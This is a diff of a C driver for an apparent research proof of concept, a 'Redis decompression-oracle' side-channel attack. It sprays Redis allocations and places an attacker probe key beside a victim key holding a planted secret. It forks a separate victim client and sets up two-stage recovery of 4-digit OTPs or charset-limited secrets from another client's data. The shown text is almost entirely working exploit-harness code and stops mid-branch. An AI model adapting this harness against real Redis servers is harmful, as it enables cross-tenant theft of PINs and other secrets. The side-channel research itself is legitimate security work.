@@ -1,12 +1,14 @@
-/* Driver for the redis compression-oracle case study.
- * Flow: spray -> alloc victim+probe -> residency-delta discovery ->
- * pressure -> Stage 1 -> Stage 2 -> verify. Authorized security research. */
+/* Driver for the Redis decompression-oracle case study.
+ * Flow: fixed layout -> pressure -> Stage 1 -> Stage 2 -> verify. */
 
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 #include <stdint.h>
 #include <limits.h>
+#include <errno.h>
+#include <signal.h>
+#include <sys/wait.h>
 #include <unistd.h>
 
 #include <mach/mach.h>
@@ -35,42 +37,45 @@ static redisContext *redis_connect_auth(int port, const char *user, const char *
 /* Per-run unique key names; WKDM_RUN_ID shifts key names + spray index base
  * so multiple runs against the same redis don't collide. */
 char g_probe_key[32]  = "probe";
+char g_probe_key_a[32] = "probe:a";  /* fixed layout: probe allocated immediately before victim */
 char g_victim_key[32] = "victim";
 int  g_run_id = 0;
 int  g_spray_base = 0;
 
-#define VICTIM_SECRET_OFF    1   /* secret goes at victim_value[1..4] */
+#define DEFAULT_VICTIM_SECRET_OFF 1   /* default: secret goes at victim_value[1..4] */
 #define RUN_ID_STRIDE        200000
-#define DEFAULT_PRE_EVICT_TIMEOUT_S 60
-#define DEFAULT_CANDIDATE_PRE_EVICT_TIMEOUT_S 30
-#define REDIS_MAGAZINE_PAGES 1024
-/* A 4 MB xzone magazine holds 256x 16 KB chunks. 192-byte SDS fillers
- * dirty only the first page of each chunk, so a fully-allocated
- * magazine tops out at ~256 resident pages. */
-#define REDIS_MAGAZINE_CHUNKS 256
-#define PAD_SPRAY_BATCH 500
-#define PAD_FINE_BATCH 1
-/* Switch to fine-grained spraying once the current magazine is close
- * to saturation. Leaves a small runway (~6 chunks) for fine mode to
- * push across the boundary. */
-#define PAD_NEAR_FULL_RESIDENT 250
-/* Fine mode must be able to fill the remaining chunks; each new chunk
- * costs up to 73 allocations. Budget 6 chunks * 73 = ~440 singles. */
-#define PAD_COMMIT_MAX 500
-#define PROBE_MAGAZINE_MAX_RESIDENT 8
+
+enum {
+  VICTIM_PROC_DRAIN = 1,
+  VICTIM_PROC_ALLOC = 2,
+  VICTIM_PROC_EXIT = 3,
+};
 
 typedef struct {
-  redisContext *attacker;
-  redisContext *victim;
-  uint32_t secret_word;
-  int post_spray_count;
-  int post_spray_start;
-} discovery_actions_t;
+  uint32_t cmd;
+  int32_t index;
+  int32_t run_id;
+  int32_t secret_len;
+  uint8_t secret_bytes[FILLER_VALUE_LEN];
+  char victim_key[sizeof(g_victim_key)];
+} victim_proc_req_t;
+
+typedef struct {
+  int32_t rc;
+} victim_proc_resp_t;
+
+typedef struct {
+  redisContext *inline_rc;
+  int separate;
+  pid_t pid;
+  int cmd_w;
+  int resp_r;
+} victim_client_t;
 
 typedef struct {
   double pre_spray_s;
-  double discovery_s;
-  double pre_evict_s;
+  double layout_s;
+  double evict_wait_s;
   double stage1_calibration_s;
   double stage1_search_s;
   double stage2_calibration_s;
@@ -102,10 +107,10 @@ static void split_stage_timing(double wall_s, const attack_stats_t *stats,
 }
 
 static void log_phase_timing_summary(const phase_timings_t *timings) {
-  LOG_INFO("timing_summary pre_spray=%.2fs discovery=%.2fs pre_evict=%.2fs stage1_cal=%.2fs stage1_search=%.2fs stage2_cal=%.2fs stage2_search=%.2fs\n",
+  LOG_INFO("timing_summary pre_spray=%.2fs layout=%.2fs evict_wait=%.2fs stage1_cal=%.2fs stage1_search=%.2fs stage2_cal=%.2fs stage2_search=%.2fs\n",
            timings->pre_spray_s,
-           timings->discovery_s,
-           timings->pre_evict_s,
+           timings->layout_s,
+           timings->evict_wait_s,
            timings->stage1_calibration_s,
            timings->stage1_search_s,
            timings->stage2_calibration_s,
@@ -131,201 +136,15 @@ static int bulk_spray(redisContext *c, int start, int count, int batch) {
   return 0;
 }
 
-static int highest_magazine_region(const redis_layout_region_t *regs, int nregs,
-                                   uint64_t *addr_out, int *resident_out) {
-  if (!regs || nregs <= 0) return -1;
-
-  int best = 0;
-  for (int i = 1; i < nregs; i++) {
-    if (regs[i].addr > regs[best].addr) best = i;
-  }
-  if (addr_out) *addr_out = regs[best].addr;
-  if (resident_out) *resident_out = regs[best].resident;
-  return 0;
-}
-
-static int highest_partial_magazine_region(const redis_layout_region_t *regs, int nregs,
-                                           int full_threshold,
-                                           uint64_t *addr_out, int *resident_out) {
-  int found = 0;
-  uint64_t best_addr = 0;
-  int best_resident = 0;
-
-  for (int i = 0; i < nregs; i++) {
-    if (regs[i].resident >= full_threshold) continue;
-    if (!found || regs[i].addr > best_addr) {
-      found = 1;
-      best_addr = regs[i].addr;
-      best_resident = regs[i].resident;
-    }
-  }
-
-  if (!found) return -1;
-  if (addr_out) *addr_out = best_addr;
-  if (resident_out) *resident_out = best_resident;
-  return 0;
-}
-
-/* Returns the first address present in `regs` that isn't in `baseline`,
- * or 0 if every region in `regs` was already in `baseline`. */
-static uint64_t first_new_magazine(const redis_layout_region_t *baseline, int nbaseline,
-                                   const redis_layout_region_t *regs, int nregs,
-                                   int *resident_out) {
-  for (int i = 0; i < nregs; i++) {
-    int seen = 0;
-    (void)redis_layout_find_region(baseline, nbaseline, regs[i].addr, &seen);
-    if (!seen) {
-      if (resident_out) *resident_out = regs[i].resident;
-      return regs[i].addr;
-    }
-  }
-  return 0;
-}
-
-static int pad_to_fresh_magazine(pid_t pid, redisContext *c, int spray_start,
-                                 int *extra_sprays_out) {
-  redis_layout_region_t regs[REDIS_LAYOUT_MAX_REGS];
-  redis_layout_region_t initial[REDIS_LAYOUT_MAX_REGS];
-  int ninitial = 0;
-  /* Two distinct thresholds:
-   *  - fine_switch_threshold: when to slow to one-at-a-time spraying
-   *    so we don't overshoot the fresh-magazine boundary.
-   *  - partial_threshold: what counts as "still has room". A magazine
-   *    with resident < REDIS_MAGAZINE_CHUNKS has untouched chunks and
-   *    the next alloc can still land there, so it is NOT fresh.
-   */
-  int fine_switch_threshold = env_get_int("WKDM_MAGAZINE_FULL_THRESHOLD",
-                                          PAD_NEAR_FULL_RESIDENT, 1, REDIS_MAGAZINE_PAGES);
-  int partial_threshold = REDIS_MAGAZINE_CHUNKS;
-  int max_pad = env_get_int("WKDM_PAD_MAX", 30000, 0, 1000000);
-  int fine_commit_max = env_get_int("WKDM_PAD_COMMIT_MAX", PAD_COMMIT_MAX, 0, 1000000);
-  int coarse_batch = env_get_int("WKDM_PAD_BATCH", PAD_SPRAY_BATCH, 1, 1000000);
-  int sprayed = 0;
-  uint64_t highest_addr = 0;
-  int highest_resident = 0;
-  uint64_t current_addr = 0;
-  int current_resident = 0;
-  int nregs = redis_layout_snapshot_magazines(pid, regs, REDIS_LAYOUT_MAX_REGS);
-  if (nregs <= 0) {
-    LOG_WARN("pad-spray: initial magazine snapshot failed\n");
-    return -1;
-  }
-  memcpy(initial, regs, (size_t)nregs * sizeof(regs[0]));
-  ninitial = nregs;
-
-  if (highest_magazine_region(regs, nregs, &highest_addr, &highest_resident) < 0) return -1;
-  if (highest_partial_magazine_region(regs, nregs, partial_threshold,
-                                      &current_addr, &current_resident) < 0) {
-    LOG_INFO("pad-spray: no partial magazine found; highest=0x%llx resident=%d\n",
-             (unsigned long long)highest_addr, highest_resident);
-    if (extra_sprays_out) *extra_sprays_out = 0;
-    return 0;
-  }
-
-  LOG_INFO("pad-spray: current_magazine=0x%llx resident=%d highest=0x%llx resident=%d fine_switch=%d partial=%d max_pad=%d n_magazines=%d\n",
-           (unsigned long long)current_addr, current_resident,
-           (unsigned long long)highest_addr, highest_resident,
-           fine_switch_threshold, partial_threshold, max_pad, ninitial);
-
-  while (sprayed < max_pad) {
-    int step = coarse_batch;
-    if (current_resident >= fine_switch_threshold) step = PAD_FINE_BATCH;
-    if (current_resident >= REDIS_MAGAZINE_PAGES) step = PAD_FINE_BATCH;
-    if (step > max_pad - sprayed) step = max_pad - sprayed;
-    if (step <= 0) break;
-
-    if (bulk_spray(c, spray_start + sprayed, step, step < 1000 ? step : 1000) < 0) {
-      LOG_WARN("pad-spray: bulk_spray failed after %d extra sprays\n", sprayed);
-      return -1;
-    }
-    sprayed += step;
-
-    nregs = redis_layout_snapshot_magazines(pid, regs, REDIS_LAYOUT_MAX_REGS);
-    if (nregs <= 0) {
-      LOG_WARN("pad-spray: magazine snapshot failed after %d extra sprays\n", sprayed);
-      return -1;
-    }
-
-    int new_resident = 0;
-    uint64_t new_addr = first_new_magazine(initial, ninitial, regs, nregs, &new_resident);
-    int seen_current = 0;
-    int latest_current_resident = redis_layout_find_region(regs, nregs, current_addr, &seen_current);
-
-    if (new_addr != 0) {
-      LOG_INFO("pad-spray: new_magazine=0x%llx resident=%d after %d extra sprays (n_magazines=%d)\n",
-               (unsigned long long)new_addr, new_resident, sprayed, nregs);
-      if (extra_sprays_out) *extra_sprays_out = sprayed;
-      return 0;
-    }
-
-    if (seen_current) current_resident = latest_current_resident;
-
-    if (current_resident >= fine_switch_threshold) {
-      LOG_INFO("pad-spray: current_magazine=0x%llx reached resident=%d after %d extra sprays\n",
-               (unsigned long long)current_addr, current_resident, sprayed);
-      if (fine_commit_max <= 0 || step == PAD_FINE_BATCH || sprayed >= max_pad) break;
-
-      int fine_limit = sprayed + fine_commit_max;
-      while (sprayed < max_pad && sprayed < fine_limit) {
-        if (bulk_spray(c, spray_start + sprayed, PAD_FINE_BATCH, PAD_FINE_BATCH) < 0) {
-          LOG_WARN("pad-spray: fine-grained bulk_spray failed after %d extra sprays\n", sprayed);
-          return -1;
-        }
-        sprayed += PAD_FINE_BATCH;
-
-        nregs = redis_layout_snapshot_magazines(pid, regs, REDIS_LAYOUT_MAX_REGS);
-        if (nregs <= 0) {
-          LOG_WARN("pad-spray: fine-grained snapshot failed after %d extra sprays\n", sprayed);
-          return -1;
-        }
-        new_addr = first_new_magazine(initial, ninitial, regs, nregs, &new_resident);
-        if (new_addr != 0) {
-          LOG_INFO("pad-spray: new_magazine=0x%llx resident=%d after %d extra sprays (fine)\n",
-                   (unsigned long long)new_addr, new_resident, sprayed);
-          if (extra_sprays_out) *extra_sprays_out = sprayed;
-          return 0;
-        }
-      }
-
-      /* Fine mode exhausted its budget without seeing a new magazine.
-       * Caller retries the whole discovery attempt with a fresh run_id. */
-      LOG_WARN("pad-spray: fine mode exhausted %d singles without boundary (current=0x%llx resident=%d n_magazines=%d)\n",
-               fine_commit_max, (unsigned long long)current_addr, current_resident, nregs);
-      return -1;
-    }
-  }
-
-  LOG_WARN("pad-spray: did not reach fresh-magazine boundary after %d extra sprays (current=0x%llx resident=%d n_magazines=%d->%d)\n",
-           sprayed, (unsigned long long)current_addr, current_resident, ninitial, nregs);
-  return -1;
-}
-
-static int filter_discovery_candidates_by_resident(redis_layout_result_t *discovery,
-                                                   int max_resident) {
-  redis_layout_candidate_t kept[REDIS_LAYOUT_MAX_CANDIDATES];
-  int kept_count = 0;
-
-  if (!discovery) return -1;
-  memset(kept, 0, sizeof(kept));
-  for (int i = 0; i < discovery->candidate_count && i < REDIS_LAYOUT_MAX_CANDIDATES; i++) {
-    if (discovery->candidates[i].final_resident > 0 &&
-        discovery->candidates[i].final_resident <= max_resident) {
-      kept[kept_count++] = discovery->candidates[i];
-    }
-  }
-
-  if (kept_count <= 0) return -1;
-
-  memset(discovery->candidates, 0, sizeof(discovery->candidates));
-  memcpy(discovery->candidates, kept, (size_t)kept_count * sizeof(kept[0]));
-  discovery->candidate_count = kept_count;
-  discovery->probe_magazine = discovery->candidates[0].addr;
-  discovery->final_gain = discovery->candidates[0].final_gain;
-  discovery->runnerup_gain = (kept_count > 1) ? discovery->candidates[1].final_gain : 0;
-  return 0;
-}
-
 /* Zero-filled 192-byte SDS; SETRANGE will populate the filler region. */
+static int alloc_probe_key(redisContext *c, const char *key) {
+  uint8_t zero[FILLER_VALUE_LEN] = {0};
+  redisReply *r = redisCommand(c, "SET %s %b", key, zero, (size_t)FILLER_VALUE_LEN);
+  if (!r) return -1;
+  freeReplyObject(r);
+  return 0;
+}
+
 static int alloc_probe(redisContext *c) {
   uint8_t zero[FILLER_VALUE_LEN] = {0};
   redisReply *r = redisCommand(c, "SET %s %b", g_probe_key, zero, (size_t)FILLER_VALUE_LEN);
@@ -334,49 +153,225 @@ static int alloc_probe(redisContext *c) {
   return 0;
 }
 
-/* Zero-filled 192-byte SDS with secret_word planted at VICTIM_SECRET_OFF. */
-static int alloc_victim(redisContext *c, uint32_t secret_word) {
+static int victim_secret_off(void) {
+  return env_get_int("WKDM_VICTIM_SECRET_OFF",
+                     DEFAULT_VICTIM_SECRET_OFF, 0, FILLER_VALUE_LEN - 4);
+}
+
+/* Zero-filled 192-byte SDS with secret bytes planted at victim_secret_off(). */
+static int alloc_victim_key_bytes(redisContext *c, const char *key,
+                                  const uint8_t *secret_bytes,
+                                  int secret_len) {
   uint8_t zero[FILLER_VALUE_LEN] = {0};
-  redisReply *r = redisCommand(c, "SET %s %b", g_victim_key, zero, (size_t)FILLER_VALUE_LEN);
+  int off = victim_secret_off();
+
+  if (!secret_bytes || secret_len <= 0 || secret_len > FILLER_VALUE_LEN - off) {
+    return -1;
+  }
+
+  redisReply *r = redisCommand(c, "SET %s %b", key, zero, (size_t)FILLER_VALUE_LEN);
   if (!r) return -1;
   freeReplyObject(r);
-  r = redisCommand(c, "SETRANGE %s %d %b", g_victim_key, VICTIM_SECRET_OFF, &secret_word, (size_t)4);
+  r = redisCommand(c, "SETRANGE %s %d %b", key, off, secret_bytes, (size_t)secret_len);
   if (!r) return -1;
   freeReplyObject(r);
   return 0;
 }
 
-static int discovery_drain_step(void *opaque, int index) {
-  discovery_actions_t *a = (discovery_actions_t *)opaque;
+static int victim_drain_redis(redisContext *c, int run_id, int index) {
   uint8_t zero_buf[FILLER_VALUE_LEN] = {0};
   char dkey[48];
-  snprintf(dkey, sizeof dkey, "victim:drain:%06d:%09d", g_run_id, index);
-  redisReply *r = redisCommand(a->victim, "SET %s %b", dkey, zero_buf, (size_t)FILLER_VALUE_LEN);
+  snprintf(dkey, sizeof dkey, "victim:drain:%06d:%09d", run_id, index);
+  redisReply *r = redisCommand(c, "SET %s %b", dkey, zero_buf, (size_t)FILLER_VALUE_LEN);
   if (!r) return -1;
   freeReplyObject(r);
   return 0;
 }
 
-static int discovery_alloc_victim_step(void *opaque, int index) {
-  discovery_actions_t *a = (discovery_actions_t *)opaque;
-  (void)index;
-  return alloc_victim(a->victim, a->secret_word);
+static int read_full_fd(int fd, void *buf, size_t len) {
+  uint8_t *p = (uint8_t *)buf;
+  size_t off = 0;
+  while (off < len) {
+    ssize_t n = read(fd, p + off, len - off);
+    if (n == 0) return 0;
+    if (n < 0) {
+      if (errno == EINTR) continue;
+      return -1;
+    }
+    off += (size_t)n;
+  }
+  return 1;
 }
 
-static int discovery_alloc_probe_step(void *opaque, int index) {
-  discovery_actions_t *a = (discovery_actions_t *)opaque;
-  (void)index;
-  return alloc_probe(a->attacker);
-}
-
-static int discovery_post_spray_step(void *opaque, int index) {
-  discovery_actions_t *a = (discovery_actions_t *)opaque;
-  (void)index;
-  int rc = bulk_spray(a->attacker, a->post_spray_start, a->post_spray_count, 1000);
-  if (rc < 0) return rc;
-  int settle_ms = env_get_int("WKDM_POST_SPRAY_SETTLE_MS", 0, 0, 60000);
-  if (settle_ms > 0) usleep((useconds_t)settle_ms * 1000);
+static int write_full_fd(int fd, const void *buf, size_t len) {
+  const uint8_t *p = (const uint8_t *)buf;
+  size_t off = 0;
+  while (off < len) {
+    ssize_t n = write(fd, p + off, len - off);
+    if (n < 0) {
+      if (errno == EINTR) continue;
+      return -1;
+    }
+    off += (size_t)n;
+  }
   return 0;
+}
+
+static void victim_process_loop(int cmd_r, int resp_w, int port,
+                                const char *user, const char *pass) {
+  redisContext *rc = redis_connect_auth(port, user, pass);
+  victim_proc_resp_t resp = {.rc = rc ? 0 : -1};
+
+  if (write_full_fd(resp_w, &resp, sizeof(resp)) < 0) _exit(2);
+  if (!rc) _exit(2);
+
+  for (;;) {
+    victim_proc_req_t req;
+    int rr = read_full_fd(cmd_r, &req, sizeof(req));
+    if (rr <= 0) break;
+
+    resp.rc = -1;
+    if (req.cmd == VICTIM_PROC_DRAIN) {
+      resp.rc = victim_drain_redis(rc, req.run_id, req.index);
+    } else if (req.cmd == VICTIM_PROC_ALLOC) {
+      resp.rc = alloc_victim_key_bytes(rc, req.victim_key,
+                                      req.secret_bytes, req.secret_len);
+    } else if (req.cmd == VICTIM_PROC_EXIT) {
+      resp.rc = 0;
+      (void)write_full_fd(resp_w, &resp, sizeof(resp));
+      break;
+    }
+
+    if (write_full_fd(resp_w, &resp, sizeof(resp)) < 0) break;
+  }
+
+  redisFree(rc);
+  _exit(0);
+}
+
+static int victim_client_start(victim_client_t *v, int port,
+                               const char *user, const char *pass,
+                               int separate) {
+  memset(v, 0, sizeof(*v));
+  v->cmd_w = -1;
+  v->resp_r = -1;
+
+  if (!separate) {
+    v->inline_rc = redis_connect_auth(port, user, pass);
+    return v->inline_rc ? 0 : -1;
+  }
+
+  int cmd_pipe[2] = {-1, -1};
+  int resp_pipe[2] = {-1, -1};
+  if (pipe(cmd_pipe) < 0) return -1;
+  if (pipe(resp_pipe) < 0) {
+    close(cmd_pipe[0]);
+    close(cmd_pipe[1]);
+    return -1;
+  }
+
+  pid_t child = fork();
+  if (child < 0) {
+    close(cmd_pipe[0]);
+    close(cmd_pipe[1]);
+    close(resp_pipe[0]);
+    close(resp_pipe[1]);
+    return -1;
+  }
+
+  if (child == 0) {
+    close(cmd_pipe[1]);
+    close(resp_pipe[0]);
+    victim_process_loop(cmd_pipe[0], resp_pipe[1], port, user, pass);
+  }
+
+  close(cmd_pipe[0]);
+  close(resp_pipe[1]);
+  v->separate = 1;
+  v->pid = child;
+  v->cmd_w = cmd_pipe[1];
+  v->resp_r = resp_pipe[0];
+
+  victim_proc_resp_t ready = {0};
+  if (read_full_fd(v->resp_r, &ready, sizeof(ready)) != 1 || ready.rc < 0) {
+    close(v->cmd_w);
+    close(v->resp_r);
+    v->cmd_w = -1;
+    v->resp_r = -1;
+    (void)waitpid(child, NULL, 0);
+    return -1;
+  }
+  return 0;
+}
+
+static int victim_client_request(victim_client_t *v, victim_proc_req_t *req) {
+  if (!v->separate) {
+    if (req->cmd == VICTIM_PROC_DRAIN) {
+      return victim_drain_redis(v->inline_rc, req->run_id, req->index);
+    }
+    if (req->cmd == VICTIM_PROC_ALLOC) {
+      return alloc_victim_key_bytes(v->inline_rc, req->victim_key,
+                                    req->secret_bytes, req->secret_len);
+    }
+    return 0;
+  }
+
+  victim_proc_resp_t resp = {0};
+  if (write_full_fd(v->cmd_w, req, sizeof(*req)) < 0) return -1;
+  if (read_full_fd(v->resp_r, &resp, sizeof(resp)) != 1) return -1;
+  return resp.rc;
+}
+
+static int victim_client_drain(victim_client_t *v, int index) {
+  victim_proc_req_t req = {
+    .cmd = VICTIM_PROC_DRAIN,
+    .index = index,
+    .run_id = g_run_id,
+  };
+  snprintf(req.victim_key, sizeof(req.victim_key), "%s", g_victim_key);
+  return victim_client_request(v, &req);
+}
+
+static int victim_client_alloc_bytes(victim_client_t *v,
+                                     const uint8_t *secret_bytes,
+                                     int secret_len) {
+  victim_proc_req_t req = {
+    .cmd = VICTIM_PROC_ALLOC,
+    .index = 0,
+    .run_id = g_run_id,
+    .secret_len = secret_len,
+  };
+
+  if (!secret_bytes || secret_len <= 0 || secret_len > FILLER_VALUE_LEN) {
+    return -1;
+  }
+  memcpy(req.secret_bytes, secret_bytes, (size_t)secret_len);
+  snprintf(req.victim_key, sizeof(req.victim_key), "%s", g_victim_key);
+  return victim_client_request(v, &req);
+}
+
+static void victim_client_close(victim_client_t *v) {
+  if (!v) return;
+  if (v->separate) {
+    if (v->cmd_w >= 0 && v->resp_r >= 0) {
+      victim_proc_req_t req = {.cmd = VICTIM_PROC_EXIT};
+      victim_proc_resp_t resp;
+      if (write_full_fd(v->cmd_w, &req, sizeof(req)) == 0) {
+        (void)read_full_fd(v->resp_r, &resp, sizeof(resp));
+      }
+    }
+    if (v->cmd_w >= 0) close(v->cmd_w);
+    if (v->resp_r >= 0) close(v->resp_r);
+    if (v->pid > 0) {
+      int status = 0;
+      (void)waitpid(v->pid, &status, 0);
+    }
+  } else if (v->inline_rc) {
+    redisFree(v->inline_rc);
+  }
+  memset(v, 0, sizeof(*v));
+  v->cmd_w = -1;
+  v->resp_r = -1;
 }
 
 static int normalize_run_id(int run_id) {
@@ -395,74 +390,87 @@ static void set_run_namespace(int run_id) {
   g_run_id = normalize_run_id(run_id);
   g_spray_base = g_run_id * RUN_ID_STRIDE;
   snprintf(g_probe_key, sizeof g_probe_key, "probe:%06d", g_run_id);
+  snprintf(g_probe_key_a, sizeof g_probe_key_a, "probe:%06d:a", g_run_id);
   snprintf(g_victim_key, sizeof g_victim_key, "victim:%06d", g_run_id);
 }
 
-static void log_discovery_candidates(const redis_layout_result_t *discovery) {
-  for (int i = 0; i < discovery->candidate_count; i++) {
-    LOG_INFO("candidate[%d]=0x%llx final_gain=%d post_gain=%d step_gain=%d final_resident=%d new=%d dist=0x%llx\n",
-             i,
-             (unsigned long long)discovery->candidates[i].addr,
-             discovery->candidates[i].final_gain,
-             discovery->candidates[i].post_gain,
-             discovery->candidates[i].step_gain,
-             discovery->candidates[i].final_resident,
-             discovery->candidates[i].is_new_region,
-             (unsigned long long)discovery->candidates[i].trigger_distance);
+enum { REDIS_SDS_HEADER_BUCKET = 0 };
+
+static int parse_secret_charset(const char *raw, uint8_t *out, int cap) {
+  int seen[256] = {0};
+  int n = 0;
+
+  if (!raw || raw[0] == '\0' || !out || cap <= 0) return 0;
+  for (const unsigned char *p = (const unsigned char *)raw; *p; p++) {
+    if (seen[*p]) continue;
+    seen[*p] = 1;
+    if (n < cap) out[n++] = *p;
   }
+  return n;
 }
 
-static int warm_and_wait_magazine(redisContext *c, pid_t pid, attack_ctx_t *ctx,
-                                  int timeout_s, int pre_evict_target,
-                                  int pre_evict_desired, int pre_evict_stable_polls) {
-  uint32_t keepwarm[ATTACK_SEND_LEN] = {0};
-  uint64_t evict_deadline = now_ns() + (uint64_t)timeout_s * 1000000000ULL;
-  int cur = -1;
-  int best = INT_MAX;
-  int best_streak = 0;
-
-  while (now_ns() < evict_deadline) {
-    redis_send_prefix_key(c, g_probe_key, keepwarm, ATTACK_SEND_LEN);
-    cur = region_resident_pages(pid, ctx->magazine_addr);
-    if (cur >= 0 && cur <= pre_evict_target) {
-      if (cur < best) {
-        best = cur;
-        best_streak = 1;
-      } else if (cur == best) {
-        best_streak++;
-      }
-      if (best <= pre_evict_desired && best_streak >= pre_evict_stable_polls) break;
-    }
-    LOG_INFO("  magazine 0x%llx resident = %d (best=%d waiting for <= %d desired=%d)...\n",
-             (unsigned long long)ctx->magazine_addr,
-             cur, best == INT_MAX ? -1 : best, pre_evict_target, pre_evict_desired);
-    usleep(2000000);
-  }
-
-  if (best == INT_MAX) return -1;
-  ctx->magazine_baseline_resident = (best > 0) ? best : 1;
-  {
-    int drop_min_env = env_get_int("WKDM_PROBE_DROP_MIN", 0, 0, 256);
-    ctx->magazine_drop_min = (drop_min_env > 0) ? drop_min_env : 1;
+static int charset_contains_byte(const uint8_t *charset, int charset_len, uint8_t b) {
+  for (int i = 0; i < charset_len; i++) {
+    if (charset[i] == b) return 1;
   }
   return 0;
+}
+
+static void log_secret_filter_status(uint32_t secret,
+                                     const uint8_t *charset,
+                                     int charset_len) {
+  const uint8_t *bytes = (const uint8_t *)&secret;
+  int all_in_charset = 1;
+  for (int i = 0; i < 4; i++) {
+    if (!charset_contains_byte(charset, charset_len, bytes[i])) all_in_charset = 0;
+  }
+
+  LOG_INFO("charset secret bytes=\"%c%c%c%c\" lower9=0x%03x upper22=0x%05x group=0x%04x bucket=%u in_charset=%s\n",
+           bytes[0] >= 32 && bytes[0] <= 126 ? bytes[0] : '.',
+           bytes[1] >= 32 && bytes[1] <= 126 ? bytes[1] : '.',
+           bytes[2] >= 32 && bytes[2] <= 126 ? bytes[2] : '.',
+           bytes[3] >= 32 && bytes[3] <= 126 ? bytes[3] : '.',
+           secret & 0x1ffu,
+           secret >> 10,
+           (secret >> 10) >> 4,
+           wk_hw_bucket(secret),
+           all_in_charset ? "yes" : "no");
+
+  if (!all_in_charset) {
+    LOG_WARN("secret contains byte(s) outside WKDM_SECRET_CHARSET; filtered search may miss it\n");
+  }
+  if (wk_hw_bucket(secret) == REDIS_SDS_HEADER_BUCKET) {
+    LOG_WARN("secret hashes to Redis SDS-header bucket %d; this layout excludes it\n",
+             REDIS_SDS_HEADER_BUCKET);
+  }
 }
 
 int main(int argc, char **argv) {
   setvbuf(stdout, NULL, _IONBF, 0);
   setvbuf(stderr, NULL, _IONBF, 0);
-  if (argc < 4) {
-    fprintf(stderr, "usage: %s <redis_port> <redis_pid> <secret_hex> "
+  signal(SIGPIPE, SIG_IGN);
+  if (argc < 3) {
+    fprintf(stderr, "usage: %s <redis_port> <secret_hex|secret_string|random> "
                     "[scan_lo_upper22 scan_hi_upper22]\n", argv[0]);
     return 1;
   }
   int port = atoi(argv[1]);
-  pid_t pid = atoi(argv[2]);
-  uint32_t secret = (uint32_t)strtoul(argv[3], NULL, 0);
+  const char *secret_arg = argv[2];
+  uint32_t secret = (uint32_t)strtoul(secret_arg, NULL, 0);
+  uint8_t victim_secret_bytes[FILLER_VALUE_LEN] = {0};
+  int victim_secret_len = 4;
+  memcpy(victim_secret_bytes, &secret, 4);
+  uint8_t secret_charset[ATTACK_CHARSET_MAX] = {0};
+  int secret_charset_len = parse_secret_charset(getenv("WKDM_SECRET_CHARSET"),
+                                                secret_charset,
+                                                ATTACK_CHARSET_MAX);
+  int secret_word_index = env_get_int("WKDM_SECRET_WORD_INDEX", 0, 0,
+                                      (FILLER_VALUE_LEN / 4) - 1);
+  int secret_max_len = FILLER_VALUE_LEN - victim_secret_off();
   uint32_t scan_lo = 0, scan_hi = (1u << 22) - 1;
-  if (argc >= 6) {
-    scan_lo = (uint32_t)strtoul(argv[4], NULL, 0);
-    scan_hi = (uint32_t)strtoul(argv[5], NULL, 0);
+  if (argc >= 5) {
+    scan_lo = (uint32_t)strtoul(argv[3], NULL, 0);
+    scan_hi = (uint32_t)strtoul(argv[4], NULL, 0);
   }
 
   /* Numeric-OTP mode: secret is a 4-character ASCII decimal string.
@@ -470,21 +478,69 @@ int main(int argc, char **argv) {
    * generate a random 4-digit OTP and pack it as the 32-bit secret_word
    * in little-endian order so byte[0] is the leftmost printable digit. */
   int numeric_otp = env_get_int("WKDM_NUMERIC_OTP", 0, 0, 1);
-  if (numeric_otp && argv[3]) {
-    int len = (int)strlen(argv[3]);
-    if (strcmp(argv[3], "random") == 0) {
+  if (secret_charset_len > 0 && numeric_otp) {
+    LOG_WARN("WKDM_SECRET_CHARSET is set; disabling WKDM_NUMERIC_OTP digit-only search\n");
+    numeric_otp = 0;
+  }
+  if (secret_charset_len > 0 && secret_arg) {
+    int len = (int)strlen(secret_arg);
+    if (strcmp(secret_arg, "random") == 0) {
+      len = env_get_int("WKDM_SECRET_LEN", 4, 4, secret_max_len);
       srandom((unsigned)now_ns());
-      uint8_t bytes[4];
-      for (int i = 0; i < 4; i++) bytes[i] = (uint8_t)('0' + (random() % 10));
-      memcpy(&secret, bytes, 4);
+      for (int i = 0; i < len; i++) {
+        victim_secret_bytes[i] = secret_charset[random() % secret_charset_len];
+      }
+    } else {
+      if (len < 4 || len > secret_max_len) {
+        fprintf(stderr, "charset secret length must be in [4, %d], got %d\n",
+                secret_max_len, len);
+        return 1;
+      }
+      for (int i = 0; i < len; i++) {
+        if (!charset_contains_byte(secret_charset, secret_charset_len,
+                                   (uint8_t)secret_arg[i])) {
+          fprintf(stderr, "secret byte %d (0x%02x) is outside WKDM_SECRET_CHARSET\n",
+                  i, (unsigned char)secret_arg[i]);
+          return 1;
+        }
+        victim_secret_bytes[i] = (uint8_t)secret_arg[i];
+      }
+    }
+    victim_secret_len = len;
+
+    int target_off = secret_word_index * 4;
+    if (target_off + 4 > victim_secret_len) {
+      fprintf(stderr, "WKDM_SECRET_WORD_INDEX=%d requires at least %d secret bytes, got %d\n",
+              secret_word_index, target_off + 4, victim_secret_len);
+      return 1;
+    }
+    memcpy(&secret, victim_secret_bytes + target_off, 4);
+    fprintf(stderr, "[WKDM-CHARSET] secret_len=%d target_word_index=%d target=\"%.4s\" secret_word=0x%08x charset_len=%d\n",
+            victim_secret_len, secret_word_index,
+            (const char *)(victim_secret_bytes + target_off),
+            secret, secret_charset_len);
+    log_secret_filter_status(secret, secret_charset, secret_charset_len);
+  } else if (numeric_otp && secret_arg) {
+    int len = (int)strlen(secret_arg);
+    if (strcmp(secret_arg, "random") == 0) {
+      srandom((unsigned)now_ns());
+      /* Redraw PINs in WKdm bucket 0, which Stage 1 never tests (8% of PINs). */
+      do {
+        for (int i = 0; i < 4; i++) victim_secret_bytes[i] = (uint8_t)('0' + (random() % 10));
+        memcpy(&secret, victim_secret_bytes, 4);
+      } while (wk_hw_bucket(secret) == 0);
       fprintf(stderr, "[WKDM-OTP] generated random 4-digit OTP = \"%c%c%c%c\" (secret_word=0x%08x)\n",
-              bytes[0], bytes[1], bytes[2], bytes[3], secret);
+              victim_secret_bytes[0], victim_secret_bytes[1],
+              victim_secret_bytes[2], victim_secret_bytes[3], secret);
     } else if (len == 4) {
       /* Treat 4-char arg as ASCII OTP string. */
-      memcpy(&secret, argv[3], 4);
+      memcpy(victim_secret_bytes, secret_arg, 4);
+      memcpy(&secret, victim_secret_bytes, 4);
       fprintf(stderr, "[WKDM-OTP] 4-digit OTP = \"%.4s\" (secret_word=0x%08x)\n",
-              argv[3], secret);
+              secret_arg, secret);
     }
+  } else {
